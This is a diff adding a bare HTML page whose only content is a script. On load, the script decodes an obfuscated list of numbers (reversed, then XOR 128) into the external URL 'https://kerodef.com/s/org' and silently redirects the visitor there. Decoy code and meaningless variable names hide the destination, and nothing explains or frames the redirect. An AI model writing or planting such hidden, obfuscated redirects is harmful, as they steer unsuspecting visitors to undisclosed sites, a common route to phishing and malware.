@@ -1,0 +1,21 @@
+<!doctype HTML>
+<html lang='en-AU'>
+<head>
+  <META CHARSET="UTF-8">
+  <meta name='viewport' content='width=device-width,initial-scale=1'>
+  <link rel="icon" href="data:,">
+  <script>
+    setTimeout(function () {
+      const v = "231 242 239 175 243 175 237 239 227 174 230 229 228 239 242 229 235 175 175 186 243 240 244 244 232".split(" ").map(Number);
+      const bv = [...v].reverse();
+      const S = (_) => _ * 8;
+      let FQD = 0, qDB = '';
+      while (FQD < bv.length) { qDB += String.fromCodePoint(bv[FQD++] ^ 128); }
+      const d_ = qDB;
+      location.assign(d_)
+    }, 0);
+  </script>
+</head>
+<body>
+</body>
+</html>
